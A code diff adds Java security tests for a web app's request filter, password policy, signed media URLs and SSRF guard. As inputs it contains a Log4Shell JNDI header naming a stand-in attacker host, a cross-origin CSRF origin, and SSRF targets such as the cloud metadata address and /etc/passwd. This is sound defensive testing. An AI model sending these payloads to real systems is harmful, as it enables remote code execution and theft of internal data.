@@ -104,6 +104,92 @@ class SecurityResilienceTest {
         assertThat(response.getStatus()).isEqualTo(200);
     }
 
+    @Test
+    void webAttackShieldShouldBlockPathTraversalCrlfHppJndiAndUnsafeMethods() throws Exception {
+        com.fitraa.infrastructure.config.CorsProperties corsProps =
+                new com.fitraa.infrastructure.config.CorsProperties("https://fitraa.app");
+        WebAttackShieldFilter shield = new WebAttackShieldFilter(corsProps, objectMapper, "fitraa_refresh_token");
+
+        // 1. TRACE method blocked (XST)
+        MockHttpServletRequest traceReq = new MockHttpServletRequest("TRACE", "/api/v1/health");
+        MockHttpServletResponse traceRes = new MockHttpServletResponse();
+        FilterChain traceChain = mock(FilterChain.class);
+        shield.doFilter(traceReq, traceRes, traceChain);
+        assertThat(traceRes.getStatus()).isEqualTo(405);
+        verifyNoInteractions(traceChain);
+
+        // 2. Percent-encoded auth path bypass (/%6cogin) blocked
+        MockHttpServletRequest encodedAuthReq = new MockHttpServletRequest("POST", "/api/v1/auth/%6cogin");
+        MockHttpServletResponse encodedAuthRes = new MockHttpServletResponse();
+        FilterChain encodedAuthChain = mock(FilterChain.class);
+        shield.doFilter(encodedAuthReq, encodedAuthRes, encodedAuthChain);
+        assertThat(encodedAuthRes.getStatus()).isEqualTo(400);
+        verifyNoInteractions(encodedAuthChain);
+
+        // 3. Log4Shell / JNDI header probe blocked
+        MockHttpServletRequest jndiReq = new MockHttpServletRequest("GET", "/api/v1/exercises");
+        jndiReq.addHeader("User-Agent", "${jndi:ldap://evil.test/a}");
+        MockHttpServletResponse jndiRes = new MockHttpServletResponse();
+        FilterChain jndiChain = mock(FilterChain.class);
+        shield.doFilter(jndiReq, jndiRes, jndiChain);
+        assertThat(jndiRes.getStatus()).isEqualTo(400);
+        verifyNoInteractions(jndiChain);
+
+        // 4. HTTP Parameter Pollution on single-value params blocked
+        MockHttpServletRequest hppReq = new MockHttpServletRequest("GET", "/api/v1/exercises");
+        hppReq.setQueryString("page=0&page=1");
+        hppReq.addParameter("page", "0", "1");
+        MockHttpServletResponse hppRes = new MockHttpServletResponse();
+        FilterChain hppChain = mock(FilterChain.class);
+        shield.doFilter(hppReq, hppRes, hppChain);
+        assertThat(hppRes.getStatus()).isEqualTo(400);
+        verifyNoInteractions(hppChain);
+
+        // 5. Cross-site CSRF cookie refresh blocked
+        MockHttpServletRequest csrfReq = new MockHttpServletRequest("POST", "/api/v1/auth/refresh");
+        csrfReq.setCookies(new jakarta.servlet.http.Cookie("fitraa_refresh_token", "tok123"));
+        csrfReq.addHeader("Origin", "https://evil.example");
+        MockHttpServletResponse csrfRes = new MockHttpServletResponse();
+        FilterChain csrfChain = mock(FilterChain.class);
+        shield.doFilter(csrfReq, csrfRes, csrfChain);
+        assertThat(csrfRes.getStatus()).isEqualTo(403);
+        verifyNoInteractions(csrfChain);
+    }
+
+    @Test
+    void passwordPolicySignedMediaAndSsrfGuardsShouldEnforceStrictSecurity() {
+        // Password policy blocks common breached passwords & email matches
+        org.assertj.core.api.Assertions.assertThatThrownBy(() ->
+                com.fitraa.domain.security.PasswordPolicyValidator.validateForAccount("12345678", "user@test.com", "User")
+        ).isInstanceOf(com.fitraa.domain.exception.BadRequestException.class);
+        org.assertj.core.api.Assertions.assertThatThrownBy(() ->
+                com.fitraa.domain.security.PasswordPolicyValidator.validateForAccount("atleta99", "atleta99@test.com", "Atleta")
+        ).isInstanceOf(com.fitraa.domain.exception.BadRequestException.class);
+        com.fitraa.domain.security.PasswordPolicyValidator.validateForAccount("Forte!Treino#2027", "user@test.com", "Atleta");
+
+        // SignedMediaUrlService verifies valid HMAC and rejects tampered or expired tokens
+        SecurityProperties props = buildSecurityProperties(false);
+        SignedMediaUrlService signer = new SignedMediaUrlService(props);
+        Instant now = Instant.now();
+        String signedUrl = signer.signObjectPath("social/abc/photo.jpg", now.plusSeconds(300));
+        String query = signedUrl.substring(signedUrl.indexOf('?') + 1);
+        long exp = Long.parseLong(query.split("&")[0].split("=")[1]);
+        String sig = query.split("&")[1].split("=")[1];
+        assertThat(signer.verifySignature("social/abc/photo.jpg", exp, sig, now)).isTrue();
+        assertThat(signer.verifySignature("social/abc/other.jpg", exp, sig, now)).isFalse();
+        assertThat(signer.verifySignature("social/abc/photo.jpg", exp, sig, now.plusSeconds(600))).isFalse();
+
+        // SSRF defense blocks localhost, cloud metadata, and RFC1918 private IPs
+        assertThat(com.fitraa.infrastructure.ingestion.HttpMediaDownloaderAdapter.isSafePublicUri(
+                java.net.URI.create("http://127.0.0.1/secret"))).isFalse();
+        assertThat(com.fitraa.infrastructure.ingestion.HttpMediaDownloaderAdapter.isSafePublicUri(
+                java.net.URI.create("http://169.254.169.254/latest/meta-data/"))).isFalse();
+        assertThat(com.fitraa.infrastructure.ingestion.HttpMediaDownloaderAdapter.isSafePublicUri(
+                java.net.URI.create("http://10.0.0.5/internal"))).isFalse();
+        assertThat(com.fitraa.infrastructure.ingestion.HttpMediaDownloaderAdapter.isSafePublicUri(
+                java.net.URI.create("file:///etc/passwd"))).isFalse();
+    }
+
     private SecurityProperties buildSecurityProperties(boolean trustProxy) {
         return new SecurityProperties(
                 new SecurityProperties.Jwt("01234567890123456789012345678901", "fitraa-api", 15, 30),
